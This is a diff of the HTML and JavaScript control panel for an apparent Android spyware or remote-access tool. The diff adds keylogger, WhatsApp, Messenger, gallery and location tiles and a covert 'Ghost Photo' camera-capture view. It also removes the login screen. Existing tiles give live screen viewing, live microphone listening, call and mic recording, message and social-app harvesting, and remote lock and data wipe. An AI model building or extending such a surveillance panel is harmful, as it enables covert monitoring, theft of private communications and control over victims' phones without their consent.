-    <div class="back" onclick="backToList()">
-      <svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg>
-    </div>
-    <div class="title" id="detailTitle">—</div>
-    <div class="status-pill" id="detailStatus"><span class="status-dot"></span><span id="detailStatusTxt">Offline</span></div>
-  </div>
-
   <div id="detailBody"></div>
-
   <div class="tabs" id="detailTabs">
     <div class="tab on" data-tab="monitor">
       <svg viewBox="0 0 24 24"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
@@ -459,9 +356,7 @@
   </div>
 </div>
 
-<!-- ═══════════════════════════════════════════════════════════════ -->
-<!-- SUB-PAGE (contacts, gallery, usage, etc.)                      -->
-<!-- ═══════════════════════════════════════════════════════════════ -->
+<!-- SUB PAGE -->
 <div id="subPage" class="wrap hidden">
   <div class="topbar">
     <div class="back" onclick="closeSub()">
@@ -473,18 +368,14 @@
   <div id="subBody"></div>
 </div>
 
-<!-- ═══════════════════════════════════════════════════════════════ -->
-<!-- VNC VIEWER                                                     -->
-<!-- ═══════════════════════════════════════════════════════════════ -->
-<div id="vncView" class="vnc-view">
-  <div class="vnc-top">
-    <button onclick="closeVNC()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></button>
-    <button><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12" y2="8.01"/></svg></button>
+<!-- VNC VIEWER -->
+<div id="vncView" class="viewer">
+  <div class="viewer-top">
+    <div class="vb" onclick="closeVNC()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></div>
+    <div class="vb"><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12" y2="8.01"/></svg></div>
   </div>
-  <div class="vnc-frame" id="vncFrame">
-    <div class="spinner"></div>
-  </div>
-  <div class="vnc-ctrl">
+  <div class="viewer-frame" id="vncFrame"><div class="spinner" style="border-top-color:#fff"></div></div>
+  <div class="viewer-ctrl">
     <div class="vnc-btn" id="vncMute" onclick="toggleVncMute()">
       <svg viewBox="0 0 24 24"><path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"/><path d="M19 10v2a7 7 0 0 1-14 0v-2"/></svg>
       <span id="vncMuteTxt">Mute</span>
@@ -504,12 +395,11 @@
   </div>
 </div>
 
-<!-- ═══════════════════════════════════════════════════════════════ -->
-<!-- LIVE AUDIO                                                     -->
-<!-- ═══════════════════════════════════════════════════════════════ -->
-<div id="audioView" class="audio-view">
-  <div class="vnc-top">
-    <button onclick="closeAudio()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></button>
+<!-- LIVE AUDIO -->
+<div id="audioView" class="viewer">
+  <div class="viewer-top">
+    <div class="vb" onclick="closeAudio()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></div>
+    <div class="vb"><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12" y2="8.01"/></svg></div>
   </div>
   <div class="audio-center">
     <div class="audio-ring" id="audioRing">
@@ -518,7 +408,7 @@
     <div class="waveform" id="waveform"></div>
     <div class="live-tag">* LIVE</div>
   </div>
-  <div class="vnc-ctrl">
+  <div class="viewer-ctrl">
     <div class="vnc-btn" id="audioMuteBtn" onclick="toggleAudioMute()">
       <svg viewBox="0 0 24 24"><path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"/></svg>
       <span id="audioMuteTxt">Mute</span>
@@ -534,29 +424,48 @@
   </div>
 </div>
 
+<!-- GHOST PHOTO -->
+<div id="ghostView" class="viewer">
+  <div class="viewer-top">
+    <div class="vb" onclick="closeGhost()"><svg viewBox="0 0 24 24"><path d="M15 18l-6-6 6-6"/></svg></div>
+    <div class="vt" id="ghostTitle">Ghost Photo - Back</div>
+    <div style="width:38px"></div>
+  </div>
+  <div class="viewer-frame" id="ghostFrame"><div class="spinner" style="border-top-color:#fff"></div></div>
+  <div class="viewer-ctrl">
+    <div class="vnc-btn green" id="ghostBackBtn" onclick="ghostCapture('back')">
+      <svg viewBox="0 0 24 24"><rect x="5" y="2" width="14" height="20" rx="2"/><circle cx="12" cy="6" r="1"/><path d="M9 18h6"/></svg>
+      <span>Back</span>
+    </div>
+    <div class="vnc-btn blue" onclick="ghostRotate()">
+      <svg viewBox="0 0 24 24"><path d="M21 12a9 9 0 0 1-9 9c-2.5 0-4.8-1-6.5-2.7"/><path d="M3 12a9 9 0 0 1 9-9c2.5 0 4.8 1 6.5 2.7"/></svg>
+      <span>Rotate</span>
+    </div>
+    <div class="vnc-btn" onclick="ghostRetake()">
+      <svg viewBox="0 0 24 24"><path d="M23 4v6h-6"/><path d="M1 20v-6h6"/><path d="M3.51 9a9 9 0 0 1 14.85-3.36L23 10"/></svg>
+      <span>Retake</span>
+    </div>
+    <div class="vnc-btn" id="ghostFrontBtn" onclick="ghostCapture('front')">
+      <svg viewBox="0 0 24 24"><rect x="3" y="6" width="18" height="12" rx="2"/><circle cx="9" cy="12" r="2"/><path d="M15 10h4M15 14h4"/></svg>
+      <span>Front</span>
+    </div>
+  </div>
+</div>
+
 <div class="toast" id="toast"></div>
 
 <script>
-/* ═══════════════════════════════════════════════════════════════
-   CONFIG — set this to your backend URL
-   ═══════════════════════════════════════════════════════════════ */
 const API_BASE = window.location.origin;
 const WS_BASE  = API_BASE.replace(/^http/, "ws");
-/* ═══════════════════════════════════════════════════════════════ */
+
 let state = {
-  role: null,          // 'admin' | 'user'
-  name: null,
-  devices: [],
-  currentDevice: null,
-  currentTab: 'monitor',
-  ws: null,
-  vncDeviceId: null,
-  audioDeviceId: null,
-  audioMuted: false,
-  vncMuted: false,
+  devices: [], currentDevice: null, currentDeviceId: null,
+  currentTab: 'monitor', ws: null,
+  vncDeviceId: null, audioDeviceId: null, ghostDeviceId: null, ghostSide: 'back', ghostRotation: 0,
+  audioMuted: false, vncMuted: false,
+  galleryKind: 'photo',
 };
 
-/* ─── helpers ─────────────────────────────────────────────── */
 const $ = id => document.getElementById(id);
 function show(id){ $(id).classList.remove('hidden'); }
 function hide(id){ $(id).classList.add('hidden'); }
@@ -566,7 +475,6 @@ function toast(msg, ms=2200){
 }
 async function api(path, opts={}){
   const r = await fetch(API_BASE + path, {
-    credentials: 'include',
     headers: { 'Content-Type': 'application/json', ...(opts.headers||{}) },
     ...opts,
   });
@@ -576,134 +484,91 @@ async function api(path, opts={}){
   return data;
 }
 
-/* ─── login ───────────────────────────────────────────────── */
-let loginMode = 'user';
-$('tabUser').onclick = () => { loginMode='user'; $('tabUser').classList.add('on'); $('tabAdmin').classList.remove('on');
-  $('codeInput').placeholder='XXXX-XXXX-XXXX'; $('loginErr').textContent=''; };
-$('tabAdmin').onclick = () => { loginMode='admin'; $('tabAdmin').classList.add('on'); $('tabUser').classList.remove('on');
-  $('codeInput').placeholder='master key'; $('loginErr').textContent=''; };
-
-$('loginBtn').onclick = doLogin;
-$('codeInput').addEventListener('keydown', e => { if(e.key === 'Enter') doLogin(); });
-
-async function doLogin(){
-  const val = $('codeInput').value.trim();
-  if(!val){ $('loginErr').textContent='enter a code'; return; }
-  $('loginErr').textContent='';
-  try {
-    const ep = loginMode === 'admin' ? '/api/auth/admin/login' : '/api/auth/user/login';
-    const body = loginMode === 'admin' ? {master_key: val} : {code: val};
-    const r = await api(ep, {method:'POST', body: JSON.stringify(body)});
-    state.role = r.role; state.name = r.name || null;
-    hide('login'); show('devicesPage');
-    loadDevices();
-    connectDashboardWS();
-  } catch(e){
-    $('loginErr').textContent = e.message || 'login failed';
+/* ─── DEVICE PICKER ─────────────────────────────────────── */
+function updateDevicePicker(){
+  const d = state.currentDevice;
+  $('dpName').textContent = d ? (d.model || d.device_uid || 'Device') : 'No device';
+  const online = d && d.status === 'online';
+  $('dpStatus').className = 'dp-status ' + (online ? 'on' : 'off');
+  $('dpStatusTxt').textContent = online ? 'Online' : 'Offline';
+}
+function renderDeviceMenu(){
+  const list = $('dmList');
+  if(state.devices.length === 0){
+    list.innerHTML = `<div class="dm-empty">No devices connected</div>`;
+    return;
   }
+  list.innerHTML = '';
+  state.devices.forEach(d => {
+    const online = d.status === 'online';
+    const initial = (d.model || d.device_uid || '?').slice(0,1).toUpperCase();
+    const item = document.createElement('div');
+    item.className = 'dm-item';
+    item.innerHTML = `
+      <div class="dm-avatar">${d.avatar_url ? `<img src="${d.avatar_url}">` : initial}</div>
+      <div style="min-width:0;flex:1">
+        <div class="dm-n">${d.model || d.device_uid || 'Unknown'}</div>
+        <div class="dm-m">${online ? 'Online' : 'Offline'}${d.battery!=null ? ' · ' + d.battery + '%' : ''}</div>
+      </div>
+      <div class="dm-dot ${online ? 'on' : ''}"></div>`;
+    item.onclick = (e) => { e.stopPropagation(); selectDevice(d.id); };
+    list.appendChild(item);
+  });
 }
-
-async function doLogout(){
-  try { await api('/api/auth/logout', {method:'POST'}); } catch(e){}
-  state.role = null; state.devices = []; state.currentDevice = null;
-  if(state.ws){ state.ws.close(); state.ws = null; }
-  hide('devicesPage'); hide('detailPage'); hide('subPage');
-  show('login');
-  $('codeInput').value = '';
+function toggleDeviceMenu(ev){
+  ev.stopPropagation();
+  renderDeviceMenu();
+  $('deviceMenu').classList.toggle('on');
 }
+document.addEventListener('click', () => $('deviceMenu').classList.remove('on'));
 
-/* ─── devices list ────────────────────────────────────────── */
+/* ─── DEVICES ───────────────────────────────────────────── */
 async function loadDevices(){
   try {
     const list = await api('/api/devices');
     state.devices = list;
-    renderDeviceList();
-  } catch(e){
-    toast('Failed to load devices: ' + e.message);
-    $('devCount').textContent = '0';
-    $('devEmpty').classList.remove('hidden');
-  }
+    if(state.currentDevice){
+      const fresh = list.find(x => x.id === state.currentDevice.id);
+      if(fresh){
+        state.currentDevice = { ...state.currentDevice, ...fresh };
+        updateDevicePicker();
+      }
+    }
+  } catch(e){ /* ignore */ }
 }
 
-function renderDeviceList(){
-  $('devCount').textContent = state.devices.length + ' total';
-  const wrap = $('devList');
-  wrap.innerHTML = '';
-  if(state.devices.length === 0){
-    $('devEmpty').classList.remove('hidden');
-    return;
-  }
-  $('devEmpty').classList.add('hidden');
-  state.devices.forEach(d => {
-    const row = document.createElement('div');
-    row.className = 'device-row';
-    const initial = (d.model || d.device_uid || '?').slice(0,1).toUpperCase();
-    const online = d.is_online || d.status === 'online';
-    row.innerHTML = `
-      <div class="dev-avatar">${d.avatar_url ? `<img src="${d.avatar_url}">` : initial}</div>
-      <div class="dev-info">
-        <div class="name">${d.model || d.device_uid || 'Unknown device'}</div>
-        <div class="meta">${online ? 'Online' : 'Offline'}${d.battery!=null ? ' · ' + d.battery + '%' : ''}</div>
-      </div>
-      <div class="dev-online ${online ? '' : 'off'}"></div>
-    `;
-    row.onclick = () => openDevice(d.id);
-    wrap.appendChild(row);
-  });
-}
-
-/* ─── device detail ───────────────────────────────────────── */
-async function openDevice(id){
+/* ─── SELECT DEVICE ─────────────────────────────────────── */
+function selectDevice(id){
   const d = state.devices.find(x => x.id === id);
   if(!d) return;
-  state.currentDevice = d;
-  state.currentTab = 'monitor';
-  $('detailTitle').textContent = d.model || d.device_uid || 'Device';
-  const online = d.is_online || d.status === 'online';
-  $('detailStatus').className = 'status-pill ' + (online ? '' : 'off');
-  $('detailStatusTxt').textContent = online ? 'Online' : 'Offline';
-  hide('devicesPage'); show('detailPage');
-  updateTabs();
-  renderDetail();
-}
-
-function backToList(){
-  hide('detailPage'); hide('subPage'); show('devicesPage');
-  state.currentDevice = null;
-  loadDevices();
+  state.currentDevice = d; state.currentTab = 'monitor';
+  $('deviceMenu').classList.remove('on');
+  updateDevicePicker(); updateTabs(); renderDetail(); connectWS(id);
 }
 
 document.querySelectorAll('#detailTabs .tab').forEach(t => {
-  t.onclick = () => {
-    state.currentTab = t.dataset.tab;
-    updateTabs();
-    renderDetail();
-  };
+  t.onclick = () => { state.currentTab = t.dataset.tab; updateTabs(); renderDetail(); };
 });
 function updateTabs(){
-  document.querySelectorAll('#detailTabs .tab').forEach(t => {
-    t.classList.toggle('on', t.dataset.tab === state.currentTab);
-  });
+  document.querySelectorAll('#detailTabs .tab').forEach(t =>
+    t.classList.toggle('on', t.dataset.tab === state.currentTab));
 }
 
+/* ─── RENDER DASHBOARD ──────────────────────────────────── */
 function renderDetail(){
   const d = state.currentDevice;
-  if(!d) return;
-  const body = $('detailBody');
-  body.innerHTML = '';
+  const body = $('detailBody'); body.innerHTML = '';
 
-  // top banner
+  const online = d && d.status === 'online';
   const banner = document.createElement('div');
-  banner.className = 'banner';
-  banner.innerHTML = `<div class="dot"></div><span>Connected to ITACHI ADMIRE</span>`;
+  banner.className = 'banner' + (online ? '' : ' off');
+  banner.innerHTML = `<div class="dot"></div><span>${d ? (online ? 'Connected · live sync active' : 'Device offline') : 'No device connected'}</span>`;
   body.appendChild(banner);
 
-  // profile card
-  const card = document.createElement('div');
-  card.className = 'card';
-  const battery = d.battery;
+  const card = document.createElement('div'); card.className = 'card';
+  const battery = d ? d.battery : null;
   const batClass = battery == null ? '' : battery < 20 ? 'low' : battery < 50 ? 'mid' : '';
-  const initial = (d.model || d.device_uid || '?').slice(0,1).toUpperCase();
+  const initial = d ? (d.model || d.device_uid || '?').slice(0,1).toUpperCase() : '—';
   card.innerHTML = `
     <div class="profile-head">
       <svg viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="16" rx="2"/><line x1="3" y1="10" x2="21" y2="10"/></svg>
@@ -711,15 +576,15 @@ function renderDetail(){
     </div>
     <div class="profile-body">
       <div class="profile-avatar">
-        ${d.avatar_url ? `<img src="${d.avatar_url}">` : initial}
+        ${d && d.avatar_url ? `<img src="${d.avatar_url}">` : initial}
         <div class="edit"><svg viewBox="0 0 24 24"><path d="M12 20h9"/><path d="M16.5 3.5a2.121 2.121 0 0 1 3 3L7 19l-4 1 1-4L16.5 3.5z"/></svg></div>
       </div>
       <div class="profile-rows">
-        <div class="prow"><span class="k">Model</span><span class="v">${d.model || '—'}</span></div>
-        <div class="prow"><span class="k">Battery</span><span class="v">${d.battery!=null ? d.battery+'%' : '—'}${d.battery_status?' · '+d.battery_status:''}</span></div>
-        <div class="prow"><span class="k">Network</span><span class="v">${d.network || '—'}</span></div>
-        <div class="prow"><span class="k">SIM 1</span><span class="v">${d.sim1 || '—'}</span></div>
-        <div class="prow"><span class="k">Android</span><span class="v">${d.android_ver || '—'}</span></div>
+        <div class="prow"><span class="k">Model</span><span class="v">${d && d.model ? d.model : '—'}</span></div>
+        <div class="prow"><span class="k">Battery</span><span class="v">${d && d.battery!=null ? d.battery+'%' : '—'}${d && d.battery_status ? ' · '+d.battery_status : ''}</span></div>
+        <div class="prow"><span class="k">Network</span><span class="v">${d && d.network ? d.network : '—'}</span></div>
+        <div class="prow"><span class="k">SIM 1</span><span class="v">${d && d.sim1 ? d.sim1 : '—'}</span></div>
+        <div class="prow"><span class="k">Android</span><span class="v">${d && d.android_ver ? d.android_ver : '—'}</span></div>
       </div>
     </div>
     <div class="battery-bar"><div class="battery-fill ${batClass}" style="width:${battery||0}%"></div></div>
@@ -734,11 +599,8 @@ function renderDetail(){
   `;
   body.appendChild(card);
 
-  // tiles
-  const grid = document.createElement('div');
-  grid.className = 'tile-grid';
-  const tiles = tilesForTab(state.currentTab);
-  tiles.forEach(t => {
+  const grid = document.createElement('div'); grid.className = 'tile-grid';
+  tilesForTab(state.currentTab).forEach(t => {
     const el = document.createElement('div');
     el.className = 'tile ' + (t.color || '');
     el.innerHTML = `<svg viewBox="0 0 24 24">${t.icon}</svg><div class="lbl">${t.label}</div>`;
@@ -747,14 +609,13 @@ function renderDetail(){
   });
   body.appendChild(grid);
 
-  // slider interactions
   body.querySelectorAll('.slider').forEach(sl => {
     sl.onclick = (ev) => {
+      if(!state.currentDevice){ toast('No device connected'); return; }
       const r = sl.getBoundingClientRect();
       const pct = Math.round(((ev.clientX - r.left) / r.width) * 100);
       sl.querySelector('.fill').style.width = pct + '%';
-      const kind = sl.dataset.kind;
-      sendCommand(d.id, kind, {value: pct});
+      sendCommand(state.currentDevice.id, sl.dataset.kind, {value: pct});
     };
   });
 }
@@ -769,6 +630,11 @@ function tilesForTab(tab){
     { label:'Messages',    color:'', action:'messages', icon:'<path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/>' },
     { label:'Call Logs',   color:'', action:'calls', icon:'<path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91"/>' },
     { label:'Contacts',    color:'', action:'contacts', icon:'<circle cx="12" cy="8" r="4"/><path d="M4 20c0-4 4-6 8-6s8 2 8 6"/>' },
+    { label:'Gallery',     color:'', action:'gallery', icon:'<rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="M21 15l-5-5L5 21"/>' },
+    { label:'App Usage',   color:'', action:'usage', icon:'<circle cx="12" cy="12" r="10"/><path d="M12 6v6l4 2"/>' },
+    { label:'Location',    color:'', action:'location', icon:'<path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/>' },
+    { label:'App Blocker', color:'', action:'blocker', icon:'<rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/>' },
+    { label:'Keylogger',   color:'', action:'keylogger', icon:'<rect x="2" y="4" width="20" height="16" rx="2"/><line x1="6" y1="8" x2="6" y2="8.01"/><line x1="10" y1="8" x2="10" y2="8.01"/><line x1="14" y1="8" x2="14" y2="8.01"/>' },
   ];
   if(tab === 'social') return [
     { label:'Browser',   color:'', action:'browser', icon:'<circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/>' },
@@ -776,131 +642,165 @@ function tilesForTab(tab){
     { label:'Instagram', color:'', action:'instagram', icon:'<rect x="2" y="2" width="20" height="20" rx="5"/><circle cx="12" cy="12" r="4"/><circle cx="17.5" cy="6.5" r="1"/>' },
     { label:'TikTok',    color:'', action:'tiktok', icon:'<path d="M9 12a4 4 0 1 0 4 4V4a5 5 0 0 0 5 5"/>' },
     { label:'Facebook',  color:'blue', action:'facebook', icon:'<path d="M18 2h-3a5 5 0 0 0-5 5v3H7v4h3v8h4v-8h3l1-4h-4V7a1 1 0 0 1 1-1h3z"/>' },
-    { label:'Deleted Items', color:'', action:'deleted', icon:'<polyline points="3 6 5 6 21 6"/><path d="M19 6l-1 14a2 2 0 0 1-2 2H8a2 2 0 0 1-2-2L5 6"/><path d="M10 11v6M14 11v6"/>' },
-    { label:'Call Record', color:'', action:'callrec', icon:'<path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91"/>' },
-    { label:'Mic Record', color:'', action:'micrec', icon:'<rect x="9" y="2" width="6" height="12" rx="3"/><path d="M5 10v1a7 7 0 0 0 14 0v-1"/>' },
+    { label:'WhatsApp',  color:'green', action:'whatsapp', icon:'<path d="M21 11.5a8.38 8.38 0 0 1-.9 3.8 8.5 8.5 0 0 1-7.6 4.7 8.38 8.38 0 0 1-3.8-.9L3 21l1.9-5.7a8.38 8.38 0 0 1-.9-3.8 8.5 8.5 0 0 1 4.7-7.6 8.38 8.38 0 0 1 3.8-.9h.5a8.48 8.48 0 0 1 8 8v.5z"/>' },
+    { label:'Deleted',   color:'', action:'deleted', icon:'<polyline points="3 6 5 6 21 6"/><path d="M19 6l-1 14a2 2 0 0 1-2 2H8a2 2 0 0 1-2-2L5 6"/><path d="M10 11v6M14 11v6"/>' },
+    { label:'Call Rec',  color:'', action:'callrec', icon:'<path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91"/>' },
+    { label:'Mic Rec',   color:'', action:'micrec', icon:'<rect x="9" y="2" width="6" height="12" rx="3"/><path d="M5 10v1a7 7 0 0 0 14 0v-1"/>' },
   ];
   if(tab === 'control') return [
-    { label:'Wi-Fi',        color:'', action:'wifi', icon:'<path d="M5 12.55a11 11 0 0 1 14 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><line x1="12" y1="20" x2="12" y2="20.01"/>' },
-    { label:'Battery',      color:'', action:'battery', icon:'<rect x="3" y="8" width="16" height="10" rx="2"/><line x1="21" y1="12" x2="21" y2="14"/>' },
-    { label:'Files',        color:'', action:'files', icon:'<path d="M22 19a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h5l2 3h9a2 2 0 0 1 2 2z"/>' },
-    { label:'Remote Lock',  color:'red', action:'lock', icon:'<rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/>' },
-    { label:'Remote Unlock',color:'', action:'unlock', icon:'<rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 9.9-1"/>' },
-    { label:'Flashlight',   color:'', action:'flashlight', icon:'<path d="M18 2H6l-2 6h16z"/><rect x="7" y="8" width="10" height="14" rx="1"/>' },
-    { label:'Airplane',     color:'', action:'airplane', icon:'<path d="M17.8 19.2L16 11l3.5-3.5C21 6 21.5 4 21 3c-1-.5-3 0-4.5 1.5L13 8 4.8 6.2c-.5-.1-.9.1-1.1.5l-.3.5c-.2.5-.1 1 .3 1.3L9 12l-2 3H4l-1 1 3 2 2 3 1-1v-3l3-2 3.5 5.3c.3.4.8.5 1.3.3l.5-.2c.4-.3.6-.7.5-1.2z"/>' },
-    { label:'Air Alarm',    color:'', action:'alarm', icon:'<polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/><path d="M15.54 8.46a5 5 0 0 1 0 7.07"/>' },
-    { label:'Data Wipe',    color:'red', action:'wipe', icon:'<polyline points="3 6 5 6 21 6"/><path d="M19 6l-1 14a2 2 0 0 1-2 2H8a2 2 0 0 1-2-2L5 6"/>' },
-    { label:'SIM Info',     color:'', action:'siminfo', icon:'<rect x="4" y="2" width="16" height="20" rx="2"/><line x1="9" y1="7" x2="9" y2="7.01"/><line x1="12" y1="7" x2="12" y2="7.01"/><line x1="15" y1="7" x2="15" y2="7.01"/>' },
-    { label:'Geofencing',   color:'', action:'geo', icon:'<path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/>' },
-    { label:'Keywords',     color:'', action:'keywords', icon:'<circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/>' },
+    { label:'Wi-Fi',       color:'', action:'wifi', icon:'<path d="M5 12.55a11 11 0 0 1 14 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><line x1="12" y1="20" x2="12" y2="20.01"/>' },
+    { label:'Battery',     color:'', action:'battery', icon:'<rect x="3" y="8" width="16" height="10" rx="2"/><line x1="21" y1="12" x2="21" y2="14"/>' },
+    { label:'Files',       color:'', action:'files', icon:'<path d="M22 19a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h5l2 3h9a2 2 0 0 1 2 2z"/>' },
+    { label:'Remote Lock', color:'red', action:'lock', icon:'<rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/>' },
+    { label:'Remote Unlock', color:'', action:'unlock', icon:'<rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 9.9-1"/>' },
+    { label:'Flashlight',  color:'', action:'flashlight', icon:'<path d="M18 2H6l-2 6h16z"/><rect x="7" y="8" width="10" height="14" rx="1"/>' },
+    { label:'Airplane',    color:'', action:'airplane', icon:'<path d="M17.8 19.2L16 11l3.5-3.5C21 6 21.5 4 21 3c-1-.5-3 0-4.5 1.5L13 8 4.8 6.2c-.5-.1-.9.1-1.1.5l-.3.5c-.2.5-.1 1 .3 1.3L9 12l-2 3H4l-1 1 3 2 2 3 1-1v-3l3-2 3.5 5.3c.3.4.8.5 1.3.3l.5-.2c.4-.3.6-.7.5-1.2z"/>' },
+    { label:'Air Alarm',   color:'', action:'alarm', icon:'<polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"/><path d="M15.54 8.46a5 5 0 0 1 0 7.07"/>' },
+    { label:'Data Wipe',   color:'red', action:'wipe', icon:'<polyline points="3 6 5 6 21 6"/><path d="M19 6l-1 14a2 2 0 0 1-2 2H8a2 2 0 0 1-2-2L5 6"/>' },
+    { label:'SIM Info',    color:'', action:'siminfo', icon:'<rect x="4" y="2" width="16" height="20" rx="2"/><line x1="9" y1="7" x2="9" y2="7.01"/><line x1="12" y1="7" x2="12" y2="7.01"/><line x1="15" y1="7" x2="15" y2="7.01"/>' },
+    { label:'Geofencing',  color:'', action:'geo', icon:'<path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/>' },
+    { label:'Keywords',    color:'', action:'keywords', icon:'<circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/>' },
+    { label:'Messenger',   color:'blue', action:'messenger', icon:'<path d="M21 11.5a8.38 8.38 0 0 1-.9 3.8 8.5 8.5 0 0 1-7.6 4.7 8.38 8.38 0 0 1-3.8-.9L3 21l1.9-5.7a8.38 8.38 0 0 1-.9-3.8 8.5 8.5 0 0 1 4.7-7.6 8.38 8.38 0 0 1 3.8-.9h.5a8.48 8.48 0 0 1 8 8v.5z"/>' },
+    { label:'SIM Alert',   color:'', action:'simalert', icon:'<rect x="4" y="2" width="16" height="20" rx="2"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12" y2="16.01"/>' },
   ];
   return [];
 }
 
 function handleTile(action, d){
+  if(!d){ toast('No device connected'); return; }
   switch(action){
-    case 'vnc':       openVNC(d.id); break;
-    case 'audio':     openAudio(d.id); break;
-    case 'ghost':     sendCommand(d.id, 'ghost_photo', {}); toast('Ghost photo requested'); break;
-    case 'screenshot':sendCommand(d.id, 'screenshot', {}); toast('Screenshot requested'); break;
-    case 'messages':  openSub('Messages', d.id, loadMessages); break;
-    case 'calls':     openSub('Call Logs', d.id, loadCalls); break;
-    case 'contacts':  openSub('Contacts', d.id, loadContacts); break;
-    case 'files':     openSub('Files', d.id, loadFiles); break;
-    case 'battery':   openSub('Battery', d.id, loadBattery); break;
-    case 'wifi':      openSub('Wi-Fi & Hotspot', d.id, loadWifi); break;
-    case 'browser':   openSub('Browser', d.id, loadBrowser); break;
-    case 'telegram':  openSub('Telegram', d.id, ()=>loadSocial('telegram')); break;
-    case 'instagram': openSub('Instagram', d.id, ()=>loadSocial('instagram')); break;
-    case 'tiktok':    openSub('TikTok', d.id, ()=>loadSocial('tiktok')); break;
-    case 'facebook':  openSub('Facebook', d.id, ()=>loadSocial('facebook')); break;
-    case 'deleted':   openSub('Deleted Items', d.id, loadDeleted); break;
-    case 'callrec':   openSub('Call Recordings', d.id, loadCallRec); break;
-    case 'micrec':    openSub('Mic Recordings', d.id, loadMicRec); break;
-    case 'lock':      sendCommand(d.id, 'remote_lock', {}); toast('Lock requested'); break;
-    case 'unlock':    sendCommand(d.id, 'remote_unlock', {}); toast('Unlock requested'); break;
-    case 'flashlight':sendCommand(d.id, 'flashlight_toggle', {}); toast('Flashlight toggled'); break;
-    case 'airplane':  sendCommand(d.id, 'airplane_toggle', {}); toast('Airplane toggled'); break;
-    case 'alarm':     sendCommand(d.id, 'air_alarm', {}); toast('Alarm triggered'); break;
-    case 'wipe':      sendCommand(d.id, 'data_wipe', {}); toast('Data wipe requested'); break;
-    case 'siminfo':   openSub('SIM Info', d.id, loadSimInfo); break;
-    case 'geo':       openSub('Geofencing', d.id, loadGeo); break;
-    case 'keywords':  openSub('Keyword Alerts', d.id, loadKeywords); break;
+    case 'vnc': openVNC(d.id); break;
+    case 'audio': openAudio(d.id); break;
+    case 'ghost': openGhost(d.id); break;
+    case 'screenshot': sendCommand(d.id, 'screenshot', {}); toast('Screenshot requested'); break;
+    case 'messages': openSub('Messages', () => loadMessages(d.id)); break;
+    case 'calls': openSub('Call Logs', () => loadCalls(d.id)); break;
+    case 'contacts': openSub('Contacts', () => loadContacts(d.id)); break;
+    case 'gallery': openSub('Gallery', () => loadGallery(d.id)); break;
+    case 'usage': openSub('App Usage', () => loadUsage(d.id)); break;
+    case 'location': openSub('Location', () => loadLocation(d.id)); break;
+    case 'blocker': openSub('App Blocker', () => loadBlocker(d.id)); break;
